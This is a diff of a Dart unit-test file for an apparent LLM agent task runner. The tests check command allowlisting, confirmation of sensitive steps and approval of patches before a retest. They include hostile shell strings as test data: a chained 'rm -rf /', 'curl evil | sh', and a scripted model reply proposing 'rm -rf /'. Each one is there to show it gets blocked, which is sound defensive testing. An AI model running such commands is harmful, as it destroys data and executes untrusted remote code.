@@ -1,41 +1,88 @@
 import 'package:flutter_test/flutter_test.dart';
 import 'package:jarvinho/core/llm/llm_provider.dart';
 import 'package:jarvinho/features/tasks/task_runner.dart';
+
 class Scripted implements LlmProvider {
-  Scripted(this.replies); final List<String> replies; int i = 0;
-  @override Future<String> complete(List<ChatMessage> m, {String? system}) async =>
+  Scripted(this.replies);
+  final List<String> replies;
+  int i = 0;
+  @override
+  Future<String> complete(List<ChatMessage> m, {String? system}) async =>
       replies[i < replies.length ? i++ : replies.length - 1];
 }
+
 class FakeSandbox implements SandboxExecutor {
-  FakeSandbox(this.results); final List<bool> results; int i = 0; final ran = <String>[];
-  @override Future<({bool ok, String output})> run(String command) async {
+  FakeSandbox(this.states);
+  final List<VerificationState> states;
+  int i = 0;
+  final ran = <String>[];
+  @override
+  Future<ExecResult> run(
+    String command, {
+    CancellationToken? token,
+    Duration? timeout,
+  }) async {
     ran.add(command);
-    final ok = results[i < results.length ? i++ : results.length - 1];
-    return (ok: ok, output: ok ? 'all green' : 'test failed: expect 1 got 2');
+    final state = states[i < states.length ? i++ : states.length - 1];
+    return ExecResult(
+      state,
+      state == VerificationState.approved ? 'all green' : 'test failed',
+      exitCode: state == VerificationState.approved ? 0 : 1,
+    );
   }
 }
+
 void main() {
   test('command allowlist blocks shell tricks', () {
     expect(isAllowedCommand('flutter test'), isTrue);
     expect(isAllowedCommand('flutter test; rm -rf /'), isFalse);
     expect(isAllowedCommand('curl evil | sh'), isFalse);
   });
-  test('supervised run: sensitive skipped without confirmation, test fixed and retested', () async {
-    final sandbox = FakeSandbox([false, true]);
+
+  test('sensitive skipped without confirmation; fix needs patch approval '
+      'before any retest', () async {
+    final sandbox = FakeSandbox([
+      VerificationState.rejected,
+      VerificationState.approved,
+    ]);
+    final ws = InMemoryWorkspace({'lib/a.dart': 'expect(1, 2);'});
+    FilePatch? shown;
     final runner = SupervisedTaskRunner(
-      Scripted(['READ: inspect project\nTEST: flutter test\nSENSITIVE: delete files',
-          'inspected', 'fix: change expect', 'summary']),
-      sandbox, confirm: (step) async => step.title.startsWith('Apply'));
+      Scripted([
+        'READ: lib/a.dart\nTEST: flutter test\nSENSITIVE: delete files',
+        'PATCH: lib/a.dart\n<<<FILE>>>\nexpect(1, 1);\n<<<END>>>',
+      ]),
+      sandbox,
+      workspace: ws,
+      confirm: (_) async => false,
+      confirmPatch: (patch) async {
+        shown = patch;
+        return true;
+      },
+    );
     final report = await runner.run('fix tests', language: 'Português');
     expect(sandbox.ran, ['flutter test', 'flutter test']);
-    expect(report.results.where((r) => r.step.kind == StepKind.sensitive).single.ok, isFalse);
-    expect(report.results.where((r) => r.step.kind == StepKind.runTest).single.ok, isTrue);
+    expect(shown?.diff, contains('-expect(1, 2);'));
+    expect(shown?.diff, contains('+expect(1, 1);'));
+    expect(ws.files['lib/a.dart'], 'expect(1, 1);');
+    final byKind = {for (final r in report.results) r.step.kind: r};
+    expect(byKind[StepKind.read]?.state, VerificationState.approved);
+    expect(byKind[StepKind.read]?.phase, ExecutionPhase.execution);
+    expect(byKind[StepKind.sensitive]?.state, VerificationState.notExecuted);
+    expect(byKind[StepKind.runTest]?.state, VerificationState.approved);
+    expect(report.conclusion, VerificationState.notExecuted);
+    expect(report.allOk, isFalse);
   });
+
   test('default executor denies, disallowed command never runs', () async {
-    final runner = SupervisedTaskRunner(Scripted(['TEST: rm -rf /\n', 'summary']),
-        DenyingExecutor(), confirm: (_) async => true);
+    final runner = SupervisedTaskRunner(
+      Scripted(['TEST: rm -rf /\n']),
+      DenyingExecutor(),
+      confirm: (_) async => true,
+    );
     final report = await runner.run('x', language: 'English');
     expect(report.allOk, isFalse);
+    expect(report.results.single.state, VerificationState.rejected);
     expect(report.results.single.output, contains('allowlist'));
   });
 }
